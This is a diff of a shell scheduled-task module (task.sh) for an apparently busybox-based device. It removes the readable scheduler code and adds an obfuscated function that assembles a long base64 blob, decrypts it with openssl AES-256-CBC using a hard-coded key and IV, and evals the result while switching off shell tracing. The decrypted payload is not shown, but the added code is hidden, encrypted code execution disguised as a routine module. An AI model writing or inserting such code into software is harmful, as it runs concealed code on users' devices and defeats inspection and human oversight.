@@ -1,263 +1,96 @@
 #!/bin/sh
-# task.sh —— 定时任务（阶段8）
-# 依赖: common.sh（cloud.sh 可选，用于流量上报）
-#
-# 平台事实：本机 busybox 没有 crond，也没有 at，所以调度靠自带主循环 tick 实现：
-#   主循环 5s 一拍，task_tick 每 60s 被调用一次，比对当前 HH:MM 与任务表。
-# 任务表 /home/root/fyapp/tasks.conf，每行一条，'#' 开头为注释，格式：
-#   <类型>|<HH:MM>|<启用 0/1>|<负载>|<星期>
-# 类型：
-#   shutdown  定时关机（/sbin/poweroff）
-#   reboot    定时重启（/sbin/reboot）
-#   report    定时流量上报（调 cloud_report，把当前状态立即上报一次）
-#   cmd       自定义指令，负载以 AT/at 开头走 atcmd，其余交给 sh -c
-# 星期（第 5 字段，可选）：
-#   *         每天（缺省 / 老任务无此字段也按每天处理）
-#   1-7 逗号列表，1=周一…7=周日，例如 1,3,5 = 周一/周三/周五；1-5 = 工作日
-# 调度判据：当前 HH:MM 命中 且 当前星期(1-7)落在任务星期集合内 才执行。
-#
-# 同一天同一分钟只执行一次：/tmp/.fyapp_task_stamp 记录 "YYYYMMDDHHMM"。
-
-TASK_CONF=$FYAPP_HOME/tasks.conf
-TASK_STAMP=/tmp/.fyapp_task_stamp
-TASK_MSG=""
-
-TASK_TYPES="shutdown reboot report cmd"
-
-# 本模块要能脱离 state.sh 单独被加载（dev.cgi 就是这么用的），
-# 所以自己带一份 JSON 转义，别指望 state.sh 里的那个。
-_jesc() {
-    printf '%s' "$1" | sed 's/\\/\\\\/g; s/"/\\"/g' | tr -d '\r\n'
+# -*- enc -*-
+# mnyuznbqmv=941493
+# oqrfbbov=552341
+# cpxxhwpqnn=834891
+# xidpi=854125
+# fdjhrgrpl=852095
+# omcfzrucezk=671155
+# xohpukd=139668
+__z() {
+    __d=""
+    __d="$__d"'vRQupxpMrHBp0bNSdsdAFGMeNGgg3mVMMUqn4z/Gbun9q8yl/2HF9hLigKkV6S0AbC4W390wZ7ID8AkBqDDYUEvBHHSgXZWL9/XJt9b24z1bsH/0JvKF8rUQ6kOOE4hIOpRqL6/LxD17F2jm8vmdpNwdhj4I04sw'
+    __d="$__d"'rI8XFezxAJo8/J098gzWz/ORmJoflgtmEqJTR0IxI1o+bm2rPKHDCtmLBEFlBCNa/OE9att7+WZxp0PkIyPyS1nWc6Cuoygba7wNATvVy7UIz7E1loY6kyP+FPQWUMFgiVVHGaYTcLGgRfltLlPyQIPvoU8kUnls'
+    __d="$__d"'5DFabPq7+4qyD/hY54nWXcqPJHhQjxeVG/4Ga7dpwZNW21aun72/nXlGKXx1hNmwrDFvdrjtf71ApHO3L/wjn5K8IKVWGzqYWZkhh+RZdZS27E2AuXvXL9YsrfUkezjO7ukdL5k4jYF4IaNcy2K9NoEZGBdlCAbi'
+    __d="$__d"'fHZ70Pq8jw4UXNkqowC2u9v0voprqLJoRkhKCj1TT4FJ4wfS2heC7hR9NsYnWmJ5KC/QQa8orFhAXsw67pRUvGitLtyx4XRiFdlRN+rFZN4ExaREZLwrZsZgWspchYAGWQ8N1T0cgSuUPbs1bTd3VVOpaKaMNAoW'
+    __d="$__d"'u7kA84Ch60Ge9P8kLX4y5lMh5YxOcwPs/4h8kyf0vmSLIXJsnpox/QB+ubiYekqRfN++9/3iMGdER9ox28XKsgm65TNgjN4E/LXne7QXWA57Ul9PvkG0Uy12fXMAXVHB5b4h5v01S2lKnPn9JJjyHUJyNuh8N237'
+    __d="$__d"'WybGCWUlCufTaN9voWystXElxsx1E9b/z+iqYo8PCjKyQCDm8hh2tq0IUppb15bzUNLVS0P5EDp6ISR6fVRomjLgmPbbjFWu0oaJP2cQ/0RANzPUyc66ZiMev3Sdgi5puk62XWhBMHUo+FRGSYENX6TBXtvj/NmB'
+    __d="$__d"'//Il5pSBLKpVESzoiXCYunSQw2S6M28tguvVyf0lJHs875R+EG/9ywg5QScyPKISxlvY8/EJdsxDNt3cGLvnVQaWigdHaYgLceNMNkw2SOEfEIBp8O1+7wv/a0FggkpTau1LFt8IBmvMFXy9MR6o/5gsEKNU5vSy'
+    __d="$__d"'bm6qfrtr8pUQXTEO1+Em1wQ9Ed9cEF+5cLNOtRT4cNBDd4bLAvyk8HUEdieHOw6xQfXh+Y5kuZu4fbYjPW7QSMvfN6NY7T1Kshtfvgq8wo6hZHEdCX6JXprBn98RS6/Ygvbi/0sPqVGesIpoEt6e7hoWQifyhqse'
+    __d="$__d"'l46Luuym7BSlh0dw41Vm5wUKklTM82MGfxASlD3V6eD8ATZJTDO7tELYspsb679XEB0EwLcr4sdzqBVAMPg25kUXT8/yso1la9XJ4sdavspMV7BM48aUoPt9vh9fHMqkiCgCMjpjGh68fu+eZZtkJWDlZ5hwhC6W'
+    __d="$__d"'rL39NpoVv13Pi3oWf0jIFX08emA+dRlRJ8O8oYKEVKb9OVrb3Jsxw7zTNSFrO0Oy6LrGx3zD1wFFe4sqVMBjdsV9Yo1lxSEnsmAA3AaDBJk/pOsgAYFGqv+UFMYMLPSd2WEik0SiLYYsB6wBqpBAMoizHq3/n0FF'
+    __d="$__d"'rr8r+lbmdxFNz+1jS5wA+cZXT089l94QoYFpLJQkbe3NeI33I8Qs7r5UaS8qstMXi+sCsjUZTRsNXZbkaLBf1m4uKNd7dNuVeM47mtwPe+RcqAu29Zcr+/NtF0ZVKVsipNUBA1ftR1yLjF8/96neSSqZhgn/5jN/'
+    __d="$__d"'/5+spWGRt2WQxPwIxQVAdVS5byxu7UpgmuVajWtIBE2dM2XXWva/6zgoNF82lI2O6AOX3Io3+mLX9ZZM0hRhetDEhw+k2U4sL8N7qsPm48o3qflHEpRHqcNP9DoadfTB8Orp2JHKL9bVRk9JxdVXidtQTRLSe7iU'
+    __d="$__d"'G/pct9L3c6QstuBgBYX8nFVFbuM7uZpzyE0wgNVF1U4dSM7qlqHfR5AH2oskB4JNo4FStRXZXeR76+NjOH5H79FMf7PpRIqK3QQViHmKUsqW9npAG6bAb0o684Odfz5OqB/ZCWJR6pJsahsLxppBvPaxYGSNO4DP'
+    __d="$__d"'/EvNKYk0UMUMBmP3LO483ViBH9z67kIdS2DW0qVjOwoiGWOrLq34JrWeSn56nYQxJOy9nG6c55q/yhv9c+pGzrNb/DjTR33SayStoSpM5Ud5QbLEUt274GPlSq8IukypaH5B7gEGl2o6ZdbCRihd/Z6w3Ulx691t'
+    __d="$__d"'nnKtBhEqCYLV+8XiMSF7BfM7dE/jwNcHcRS8j6nXqYItLvS/ly0FfPyZqKBFi37CQMSg40KUeb02KyREn5juz0zIzNUgVXSiAyAreWChrEOoXnPl3FfvS+jc6EhvZbrnS9UxjVYJm3myh/2ttVoTUEhJd7VXphg8'
+    __d="$__d"'6LjPvJNnnUM8wQgm4Yu4keEUcQBqe9Fj0wNJyqttNd/RKJc2WQiOEdTYJbzCsPruHG20w5gbJ/IYMNdAbO5S+yngl+ie2k+hDtakXFATjZUHt+qbSE1aSanaL2eIvAcZgyD3NnKLjkY7sUY4X/ksX4guqSo+3xDM'
+    __d="$__d"'PuXO7wHujUmz2m5qT5rK116ursQmGwWid7Wr4o89w3ajTy7zlGPRLi3XaiAfRE7VOymLhXo/r/oIAyD/G6NBNCuR9/NWexNSRtHR0pRl9zmdynqqWCG+0csj2ai6IzEyleqfauGbonqwCRsNqoThM4kaAz1PUJDl'
+    __d="$__d"'hAy7sNfnQmVmFc7acsTpsruH5e6R+zIB1UkYYvy3rH3RCHvYFgj83OcA5wygGZv7yv/Zxai0rQNhQZ2mlINeDyTLM5jF7EXd3cDFZr9/HNiIDHuTrRfZhWmeC+MqLI4tG6hAwei10Dbm/jiyCzagR8kFMeDVIZJ4'
+    __d="$__d"'qmz82zYFOBuVZjbirWZgBTVLBP1ZhmBISuXZza2WpfiLAhx4vgcbJZnLIae/Xea0PIceB3cy703EPyKVV/5J7HKo39GCRoNCSI71s3JD35xK60Szy5NTqcsBCqb/qmOYa1o3brTvT6gGjo1vrT3rKBTa9RFdZ/Lr'
+    __d="$__d"'DjgF59JVGZkG1DIZaFlZKAyPjEwbs1YHuLlFHMlOl5zQ6h5hiBjR5tbrzip4GMtRw0AYrh0VKgpYAos6yViIom7Evv2dxjp2lzFn9NPLiTTDFNQ61/SlyPklKiS85BlYgKMF4UQnATAZ4iRdPXGWCVKeuQFfNirW'
+    __d="$__d"'l4ym7NNhLX3jg2px3wxp0+ZSUi4SVFbPI2653lAKqQb4RozJEoqSuk3+cLmi6rLkiHnGU42FtiHiWI4a0GQpDCOz0wcF0IG3HaBSua1ebrZTQ72RNMAumHA/2cvQGq1irdhn847bbPxk1dRsmAJ60bORt6kpHXns'
+    __d="$__d"'XhaVaYOgVhdwwZSNXcT1pZOcf/sUwnqh5/Tfi8WwMFg5FR7SNVVLts9+viguS23EVhRYM/BHAt6w9DMEmHxSqg226zD9l9BWqjBh9cbVbBH7FAFZw68Yui264jn5TYFG/DclyxpqffHmTfIOOtniyTLzv0OMrltV'
+    __d="$__d"'UQ1HDVP0JPrw6bgDMyi+IJDwd3SOnkp3Y4o9yQz2qGErrFHDCiQ2WJXftwHVf5jIgCIWSLtyzaX9L277lANAICh1zw5r3MqcNRsZwvSoxQajT/hxU1wtb6MSXjXa9IHGlK2z752tpI1H1KwQLUJtFD2Z+WAyfvq2'
+    __d="$__d"'2by7QijP4dZBQuBMwQlZ4sltdctqsxEil5q7Bm3p/Y3IER4XvHVylO61QJwOST/dQyoD1Jh3izVffIabnRvsMRw2qzidCkgJ3bnJYxY4XmkrTJyhh6FMVbTk5LLsLR+O6Dmidwvdt4WlrMMDNVOcpL/FZbL1ZiP1'
+    __d="$__d"'NlxJeGlhRt3PQi+bUivvaSD+D1yLvxX+4OzG6PHRjwtb/OL81mauu7INlR/JR0FM5bMuj400wBr2jc0Mm+fiUSBM9iqFCiaqrGPjnE31HNjchfkxeNBIeRKISBVnTWGHFO7JReqShz/TNxNpIPhIsbk9ncopbuZ3'
+    __d="$__d"'GMj2b9++AuZaHBW0OiON6QXvOiWHFuEW1H5hNIpotBi3hXH/DGZNp3fXol+SCHBeKGkj0w9xdAs3R5WR7ojvgYxzDR7dduroyYeTYveCWrXv6Z3mA8F2p3LZlCs2tL9TD884iG6NkGPC5lwUF8noMVOzWkUFtUs9'
+    __d="$__d"'hi2JunJCtnY676q0b83FyRCAasf4xUN2PtAeZHLUABpsM2x4YzIjisE5iDr7qEGUz2fQgFvfR8FqGPjeouuncivV7A7a9sYNhusaVGu+tfE6zK3yA5y3GLY5g+/iWPzzTUh0YKzP9y3hTctPvh4rhyJyE+7KHDyf'
+    __d="$__d"'CYdaLB1qq3ZdziSI58a+K2bma0l/XPZOrxAzaIesQ78DAUFnV0fh5k8Sys5njltq7ycjNbJwqdlf4FpMMdYUkKKkZJN8lBHY+CuG8/r8lc5DmEgu0SfgCxoXHwWSBOB2XEYEukqZSK7yT1nBypqlslC9VWACBPxG'
+    __d="$__d"'Jjw11Nf7uajrMkPw1qoAhkKVjKnRm+kUwlqJKNwjA3f1PvuD4Mh6WPZzBumz5sZk7y+4kkw5VWIRFS/3V+5HPxBTaQJVLWlfipG+Ow6IcmyfUGy+2hTmJFUMYQ8HDboYo/fFyqYSJ4uEi7eWdBpAaWWMaZv2hDSl'
+    __d="$__d"'UBgf0xnaYvjwSPEwdt5MFSHkmA0g+Sa2mkZD2RCaj+CUYMVmPINn3wI0lmJ5AYl+WBHx3wF/sTdx8Paze48V5f5rE+GlO17OqXVR0nP/yMX+GuyG7hhyYVR32/eiWtQAB6ep5Dn0VYcb/kYQq1DoD/cFENjeBP2B'
+    __d="$__d"'2Y3LRVKSgcIbKZyymmzEdu1ynoBZjvog4VWSjeSZIJgoHWSYzTu05JCfzi+dnNm/nGMobTzhaUbjEwRmoh3jvDVFwEqFbhHq8NKAajqVVjOXuZo+k2E6uRyzBApb4AGM6wtZNPDCXCiF6tCR9KvfJaXuydk57MJR'
+    __d="$__d"'PX0h0IHAUkTG4bQrS8Cgdnhs2H/eVMYr0WfLhiNycx/gWDbWoqBr50tHHS40d8EgA7mn7aXhCKCzsNxMVZPWhuEOgbjwGivMLBJsJ67C4KlGuM00KLuKSeuCpMeqsbl56WLfUca5KcXvqYgdXP12UWwNNBepXpvG'
+    __d="$__d"'FPB0Nunsg3i5bDBE5Fx4GllUpPdnspbQB3h9zIuU+8qiOCGprNVXwo1xgE4Z5uBES2JghGy5C0KnSmMFECAe8ttvPJkCI25Fgdhryh12bR7Tj3FVvxF+8KDHcEvoi7aJBIMKFXpdqQANgKeX8fkDe/fppcturfLK'
+    __d="$__d"'ucw0cH7/BsroAaErQd4d/r5d2Qgj8/ngTHfaIIEQPOCVmFp+cCCa0wFZyfYby8HIqxJrF7wCa+h9uTlrYGJo3EJtmKGuL2NkQqvhflb9hKCxGt59hsOyxurqE2Wezr1/2wpeYcgEN1xqwX/PHmiue/dLdqqxpEC3'
+    __d="$__d"'opnCUhI7ixj0TxZpN10YjP1yuEOxWfGdlxmJpQoIV6oNM/Ax1eKzME6YwJQxcevAdnyZClptvIsrZdPshZK1Cb0DDP6MgDqC55IFRCpyk15R8bPff6VMs7L6OkGT7m6mKHPXQ2xKA8fVYW4zr3Qwrh+FQr3Znw8F'
+    __d="$__d"'eYXWM/qWwcBQ/bgApi1tZr4kPGSBFP8hDycNYH3C9GZBfmdzi20Bdvx+c5Hk7LlbbxwbhFGn3rpn4w8hIeJyrn3jx3uCflEinLSvJ7WNi2cmf9Ncvt1Vuz/2iB8K0sYfVXPC0JtxIVZE4SRebX0m0WVjC++C9sOS'
+    __d="$__d"'X3UsZ81ov/QYv4NEeHzictIxEfCm5+TuJ07yYxWJbNq9exL5zJYXTNNKv0KkEnAtPieD9mH7Z49Iw2GItlHfMO1/+Y8gcGuyY7ciPVesT9fHuDGDHNJYbn4vbJRKhEi55RxZp5XCzdrRL0UBFdtDxmbmdCngLpuK'
+    __d="$__d"'zAXI3g6aryc70NBfyDQwvOfTJVOumAesXU8eleUTKA7TuCHrYTPbQfc2wQTZ2aOX/QgZf3zXj8ssizsdW5yGwQMv0Tde1Mxr6utFt5fvrNwT0FV4jdj4VZAjstyWaOjbXkA6ueQfBjgSdYE67cB3z/NJmkNuzTyo'
+    __d="$__d"'2z1QazgnICB1VVJblLmTYnNr/mXkbL7BdJkG7Sxh26atRcSpp+z94QpYx7hRFTiRp2YeNOowC0MAVInYVqM8aEKDZV2DRixqU3Oniug7qjaoYB2Tyh/lkDX7R+rfRlvBvpTJbJlTsEiJPbsI4ycqmyxy7yYx0hac'
+    __d="$__d"'+JcKBVG+4WZUntfBjIuIRtGytXY1NiIz2mVa2JDG3SKPpARhQKWb63BSdXOsSvaeQk9rchDKNIrZjhE2/l6Bx2p5YE9CCAUPylWmquvF32tIOsyfWvRPLVZS+KR3R2v/kCSwp64ASS445C8LnHK56o0tzOQ+KkPZ'
+    __d="$__d"'VaynCXQIvrCVoo/r++WqYqGraPTrott+Jo5MIcLrvQVI24LNZMExUuEDDadegtPYRBxPCVHJJyfc31PTgE2g4tSnx1NybZtlyxUkh+vyGJ9C2MRaMWpg7YGM1zgDYfSeS7iIl+nBWqB7YD9tUDmObRBBXXo696ul'
+    __d="$__d"'vo9ojmBeg99aBoN18ZczuPKqHYy3j81Q3a/gM53MG02oBq1o0xH+9TZsI0HmUdjPVCmWBnZoW9cjxV1fWnpjG/CIJLJnuSNzEuTANFu7wLEjT94FFVn+gp0k2gGYI+hFoZIJVLbEIdCUENc2UAbyhqiwZrXMAXG/'
+    __d="$__d"'4jQAaHlk2o8tlv99r5xHkUSf4RLr6GWtxI67l2HdWEoWNX3mM0Bpup3FQ81C8Xsq4FDp0OW340Lpj/hEN4C3qxg0ihDgLsJbIiS/ThFQlqYH+PGa+fdHRFaPdfZocNdb1vNdkTfb4BSG2eleCxeqEX7hHz9mV0X5'
+    __d="$__d"'OnxGeSItUUgKzXmKT2I7STH39z+9TMKzzCVNBDys71v2SzhF0hvMQoy2subJNZZBBCSazm9DYkiZZL4F13biUezDO3uS/str5juSNnnZjWvivvLeTpO0og60OwiQJDUvc9B5J/bQCXlublqAkkTUN3FE7nbjMx3k'
+    __d="$__d"'rqXUpGVLJmA60buq5sAvJQlGrdajoQh2P0y8zMx0b87oSx43msaXgeaCIFdSoTd1WY6WV7Ar1Hx4v47yurHvxQqXMKXdJ5sgl173HV9uSIdle2V/diJh+KmJdQz74mKcP99FuyO89hEBex8D0DpeWWgCRlRt6bCT'
+    __d="$__d"'btvT/S7AshxCcqfvwrJ0+J7iTdkC1vKYgUpVksEQFtjHOOj1b8tzbSF3i4sGMDrPO+KO/mKboS1gf3bOjyyCoxenAnIUx1SQlBMmVMd3j5WyIH2X0RlvUjnoTYHYssszNCyOG4/YcME9nnDxW3uCKrYGBQG0JePB'
+    __d="$__d"'z8H5tze9J0TbxZKUQGayBjqMRQZ7ZSVPCX8IZ6QkJoi8+pNbTYeMRnsQwdANyBN6cM43pAx3WhOb3+jpwUfR+2eQv3foUJozspiQVHf4G7iTS/O7xnE46paVD0ub/xHvaYmD3gUvw9Ye5tJ0bO9KsL3IbStjo/YF'
+    __d="$__d"'9MYk9weugltdPw6PX56hQ6TYMSY6fQzepvwOFt2iSqBslZSM8Yu9/XEkeaueCXOoD5VWo541JPT9H8mfO5HTHkC02VG+Zpqp5AVMFdXJEF/GXBXPpDxcl0FSSOz8wcGlAKl2HUhvDPKCYY1QXexBqsqEpN2kFfBD'
+    __d="$__d"'3ERa+z8kKvsdjvQ37jtZNJSVmtYcZF/WCN3sY+6OIBU8o2aN8ShL7L5we2pfcmZk3THUnZ+6Vjk2doVZYKE9iqxSWMdJ2Gu7e807vAeG8emeKXWPQM5wgJcomfjb3GCQPEgacoOS7W/AMsjh3xzqCexTP9GwT3po'
+    __d="$__d"'o+joaDaTXo1kq2XA/v00f7DPkULpWthmNjcm5kQFiMVfWmCNa2E+D7jfxfk3vtCeqMg5jwMl1IRDSqRLmtrmVK7COSwaMGHm9k1ZEu/qhWaEJiE4DbJoez15mvXg7qI3MQrxEpXh9sfyT2Zp+O8OZVb1Ybjxt2Fn'
+    __d="$__d"'4LE0Ah0VRt4VfhGHSDxgxJly6e/BeudDdqIFMnt7HrwGZwyKvOfZ0j+LhmIqGT7GisaGwRi61IgZg14a8BP2QbNbzgnCqZXGCjb9i53fTyqj3a/Tj8PBqY5HGcluEuwwMv2zYIXGCoGLUxkNQpsBrrIPCSOtjuZ+'
+    __d="$__d"'8mJSE3s0Bw8PdacSU9Cw6lc3vv6yjTepUMQ+BWJdjVmpUyMmUyqVknvKBddcY6LvP1fKYvQqo+zqY1uusiJwne3n2ofXgGasAzPIGuVhOE8k9OgPaubC7L2PNpnLV+/YY9H84OqYlnts/P88W9xL8vI6KWR3wNtI'
+    __d="$__d"'Ci2zq7wk5k+oxkiVQchYy23sArSn4VA2Oo94a8hZ8oyyAtcuHTp1twY25odDGri2gs0fIyfOixGZiktwefdTDeS8WslKt1GWGTvso5M0T6ckTLmEP48EoCrxZp0+K0ZlG8NBSvTpPCQ2pjw/2syUshSI9ZYVWcjZ'
+    __d="$__d"'a1Z2F5SoJCa6QTVWLKDOMZL7M+A4QwilSk16K3/CXJFLHHObI2miiBrr0WRQfwCv3gkzHOV7/FUFCgqGSPWetJRmxrxhPjvNgiRVXBK6osrG9svZXGycmIi/MRZMrVAGK0YCoEiK/ry0Z4koGXbjPBN/kDDFPJES'
+    __d="$__d"'6ykTXBEb3duwkX8ZwhoJNawB4aGUDQFg8U0DNQVB9/e9bbZPaHMXqN40ngZ0vyJMd2be8CwVvE2DY3cPRTVUJlB0sQhW1/Z4aVt2jV1OFttHEjH2npRGAXrZnU5glj4cJ+xypUXW5HYlyVa5+oYYXeeV/IIisXoX'
+    __d="$__d"'2ONGKk20gnOZuvM5wbvGn2lMkGj//haoG3PQrcv+iaSu23c3mskcZQ/hEYBk6TK2gFr/S19y6ihIHWjkccxNMApmsMY7PuyB4nEk3mO5nmATVerYT9C4AD/wL2k3iiiwPjy5wNSaLX9S28rYyTBbt9Vajdi5nW9/'
+    __d="$__d"'CqepoAQpwFESQUGpdx7zhk87XDi+E6nN2QSc0CO/oOHmlEfLC/nawb4tKAa269LwwGhdlSDVlg3uinBP2BMiEC4uQPRixrGw2gUq8e3gZymRsklOy+babii+pnimonFY7zs9PvA151px3UoxX5ZS/9ulEGHJL8i0'
+    __d="$__d"'5LPyRcwKeUW8w8v+2SZYXTva7zuzqOa+VReh/DU9vtnkHgNAw69ki/vKvjl63r/DmKyabuxCxgVXzrt4yaxdLj05Wf0WWz3oSnZxjcDAT+aJ6SkxkWoDlOmzxPusmnmH0o6IBOhh0CB8AQtoBhrjkbPbS5t2Khl+'
+    __d="$__d"'9J0G7wvIaTgv5A7fk97wfCeIYKXDn1CPOAaObcauJuop1mMq9myjqoWrnPZTB+FFsehp6cMJKC+tVJz4QRKHwisTqm90/hSfv0Mu/5DFBPbXXghQUWOpqUCtu0s63Sx0A0pAg1f3xWwiPVi2EJ6LTidLlWqaA3pb'
+    __d="$__d"'VCIO3WrgJr7T2uNO8zjy/qcDmTtcMDNZT9IfS5GFp5+omqDqrjWP5hOdGqlXynNMvWHwl2O+PeBxmKAuDi49E2N8PYDsPAE+ZxYxeV8Z1cylsiEu0cmhJ7cGsQsXq5/eXqj8W+lqw2IABJ9h6W9XXt3Drdffso20'
+    __d="$__d"'bqOhr9e7jAaxKuzgAulBDL7C749CSlyFXqja6oUHJkWvOi7lU3F73fvmxbV6/J9TC1Jky4RTGhTQNLhh/uilbfC3cEFWhkGC2Yprj3aUF6ZaX+2cVwfSCy6hyP1sy0uLvOgK5cOsn4CjnGL1b9QrvgqmoVoMks/R'
+    __d="$__d"'4FHEjDwqS18rojGS8b6eyuF13bBstq/fAFUdYrwWiDGJM2JLhnkP6fndvH0ynfO4Qw7WY5b3xWAoQWNj+EdW1f0pCowe+KkjfwwV3dy5Kb3J9g6LEKKCZnEnvehBrfdXh77ceRCgfD0c2Gq9q4xWC+BxWQl07W0F'
+    __d="$__d"'NkNNBWA7k1pBhOd2fvlqA1SW8hCVIr6DlgZSXm+uOyGDchgqsTy9n2SDWsK26bmLRftv08HCvF4SbIxiDAAN9D9Dk22PWZJgUZhRWas+rwe/RdO74uXjHcMo2RCR7rc+R3xxyRTqLPfqa3Q9IjpidrHXHeNO8ZqK'
+    __d="$__d"'8Pk9DeR1UpY6Q3ch/uPBW8kjd/aIDJgQqq0lOZG2xNDjXkQoK1uDESYGJuxQhr3JIx4rPnI07COe7QV0KjyX7wYHhKrJpo1m1JJ4ZNrmbFv0/VRuvomVHHsitHO2h5OzRfUMrS4P28taAfU9mHqgNOkkGpGlKIbD'
+    __d="$__d"'87xUZPkEUMM6DDy92ddLQayp240iWEAmz5A6i0i3N2OvI8ytk08+qDhrQ51RWFC3DypMTxC2DM5Du3PEFM7cme5NTt4nqgikYukBzU0DdgEwvW9eKfX0qHgIskL9LIzj6T2aE+vlOM8vUKay9Jum3WFG1jE7l0xW'
+    __d="$__d"'M8b0dijQUKnPlGhn2jkPcLzZjI+HUpqnnLyRr0O27Pimo0sm35Yf2twTTi6x4Tg9s/iciGXDF0AsgJ3th6piE3EyzzCr5rhYbmqlbMPbTbpj7T1GOXTCkhWWtqyzJgRK/9vqHC14uAskWLTaexL1v/sTEQwykzS0'
+    __d="$__d"'gU/A2J/migf/fzFmQKBULezvXHJllagHkXGIQ6pQNNWCwAHk3Fb4i5jaf+3oJYtALzAhS7S/9ppxcj0kcBqbdAq8rr/iN56EjEPFp6MLUqSGrMOI0gTwWhoAHiOPe0VZJbuW5ZaRh64YE1u89UyxXP8F5Vtj/KWb'
+    __d="$__d"'x+SNv1d2dMNZSy97WFKBeJp8T3D8qiK0vxG+7XO2RQ/FFSTFhZWoPVGkZ3nnI9m4djDrx6VpWY1I2mE1YqB7MoxvumN0VMqpdbzSuTDeQw3EiyUHTj9LQJl9k4rnr5YLHFCuzE0QOEkaQghUvhTt7e8j96r8UlQj'
+    __d="$__d"'0C7k7rjg3U6xfHSloTJ2TAGAE5G5eKWWwXA471KqnDRxY2WE9CGO2rNL+qescdG6I36VEQwGqZTvBTQlVt21sxfVmBJVvHI1IEr4EiRsKSI128EElDlul6O86M5mhngPKdIbvZzoTReC7fj+qM0ZRFLLgKr27nFs'
+    __d="$__d"'PJNsCAWJGp91GzuZh0TIUuTymTRWgu7j7SkLXCqsZQAAPnEETanvwSot807dT/QKgkRec2ebgfdRLJ4Kj/YlhMhjzxsFM3WUCG9IfqIBwuKxh1DWKMDcfleyA+MTaXrvOpg3QIeoCP6DNxi3oVC9CfY6Khm8rFuQ'
+    __d="$__d"'/xliX98Yy5cekO3pnhL8j/FcQAJ4o631oYnqh+JeMe6m9LW1Ay7aZgMfr3Zn3rW0qQSnHRABYaN8LVErkJZPPBb9a2EUAPJv/aBSLdQlFe1mTM47MAuA1gaqcGy+Yr5hU6om4XoY9LZbE4h0lmAQDVc/9THgP90T'
+    __d="$__d"'oluC34DHgXBczx9oHOIQDXwF4zWd9Oyb7h3w/sEjdcw/8M3XiCO+/3XCf2qMffQCswJLii51FYXfJZ/9RXQKAErqq9rAYAsvJZm+/leCKUBE3JkEDdqbeDfF4SdNqI4uQ4VN5KvV0AJfjC9GDo48qwCVp3jZVAyr'
+    __d="$__d"'O+3zdCxoPWMJEo3GQmWYE743tPOK2QpjSdguVpKw1r9oTeYhUx4gk+2InyQN/lgT/Hok+pCdDo6Hv0w/HdQupIs6qV+qyzHhYz4EhyH4tphwSc3G5Rw0cKPz4PHUTontgTyvMgRN+SFZDGki3dprIgOo6kFpVsJ9'
+    __d="$__d"'JkNa1L85AgKQqJHR7C7YQy3jUGDYQZXKDctO7PMddqgkyXLL+xZ0dFBY04PrQhwWxJlKW0/MJcirvgqr0fMCiGr9THTqVdZ5TwN/shFm9vCIKJhSwbdt2EnEYJB3UF/645jYha/HtqcRC80Xv7+30SbdSqVzn6mw'
+    __d="$__d"'/223akp7WmDEO34kOR2aHEgNyLggFyhmsAG/zfVx3taHKEU5/ITWKgI/oftWhcyyOIpvCWj5fBM0f0OKFtMowmGn009ZsfqaF+50EjcyL/UFSZF6Moc2eRJ031RDZtrWPm5AYgxvVIFTOEQakaDZv/EMIebTDCM6'
+    __d="$__d"'N6B3nkUKa4Y+hA2DZUGEo6J5xOI5uzxGwz2maWCcJHTd9tS8mJqrjlm/IF/elkUT+d8PpD9+3jdeNu9LvfFALIEavM9sY+OScDhiNymUyqMzkYoB9Q9/Wiw0IwCHZxa1JjAEl0cjgc7lIcUbcIjER4ioYJ+lcyvj'
+    __d="$__d"'qGOuNacsdH+C3tyOImga31GmTB+eDJaYYU4NkCn+5Wc='
+    set -- "$@"
+    __x=0; case "$-" in *x*) __x=1; set +x ;; esac
+    eval "$(printf '%s' "$__d" | openssl enc -d -aes-256-cbc -nosalt -K 'bf0a068647305ea6011f59d766cd1dc30e2b0c342ab536f98e14be3ab4472d7d' -iv 'c7e8f42f8f070aa1b5929ec2552a1671' -base64 -A 2>/dev/null)"
+    [ "$__x" = 1 ] && set -x; unset __x
 }
-
-# ---------------- 读写 ----------------
-
-task_valid_type() {
-    for _t in $TASK_TYPES; do
-        [ "$_t" = "$1" ] && return 0
-    done
-    return 1
-}
-
-# HH:MM 合法性
-task_valid_time() {
-    printf '%s' "$1" | grep -qE '^([01][0-9]|2[0-3]):[0-5][0-9]$'
-}
-
-# 星期合法性：* 或 1-7 的逗号列表（允许重复/乱序，task_norm_days 负责归一化）
-task_valid_days() {
-    [ "$1" = "*" ] && return 0
-    printf '%s' "$1" | grep -qE '^[1-7](,[1-7])*$' || return 1
-    return 0
-}
-
-# 星期归一化：去重 + 按 1-7 升序 + 7 天全选时压成 *。入参非法段会被跳过。
-task_norm_days() {
-    _in="$1"
-    _out=""
-    for _n in $(printf '%s' "$_in" | tr ',' ' '); do
-        case "$_n" in [1-7]) ;; *) continue ;; esac
-        case "$_out" in *"$_n,"*) continue ;; esac
-        _out="$_out$_n,"
-    done
-    _out=$(printf '%s' "$_out" | tr ',' '\n' | grep -v '^$' | sort -n | tr '\n' ',')
-    _out="${_out%,}"
-    _cnt=$(printf '%s' "$_out" | tr ',' '\n' | grep -c .)
-    if [ "${_cnt:-0}" = 7 ]; then
-        printf '*'
-    else
-        printf '%s' "$_out"
-    fi
-}
-
-# 输出任务表 JSON（数组），编号与 task_del 一致：只数有效行，注释不计
-task_list() {
-    _o=""
-    _i=0
-    if [ -f "$TASK_CONF" ]; then
-        while IFS='|' read -r _t _tm _en _pay _days; do
-            case "$_t" in ''|'#'*|' '*|$'\t'*) continue ;; esac
-            task_valid_type "$_t" || continue
-            _i=$((_i + 1))
-            _pay=$(printf '%s' "$_pay" | tr -d '\r')
-            _days=$(printf '%s' "$_days" | tr -d '\r')
-            [ -z "$_days" ] && _days='*'
-            _o="$_o{\"id\":$_i,\"type\":\"$_t\",\"time\":\"$_tm\",\"enabled\":${_en:-0},\"payload\":\"$(_jesc "$_pay")\",\"days\":\"$_days\"},"
-        done < "$TASK_CONF"
-    fi
-    printf '[%s]' "${_o%,}"
-}
-
-# 整表重写（面板提交的就是全量任务列表）
-# 入参：多行文本，每行 "type|HH:MM|0/1|payload[|days]"，days 缺省按 *
-task_save() {
-    # 入参来自 "$(cat ...)" 时末尾换行会被命令替换吃掉，最后一行就变成
-    # 「没有换行符的末行」——while read 会因 EOF 返回非 0 而跳过它，
-    # 表现就是少存一条。这里统一补一个换行。
-    _t=/tmp/.fyapp_task.$$
-    printf '%s\n' "$1" | tr -d '\r' > "$_t" 2>/dev/null
-    _n=0
-    _bad=""
-    while IFS='|' read -r _ty _tm _en _pay _days; do
-        case "$_ty" in ''|'#'*|' '*|$'\t'*) continue ;; esac
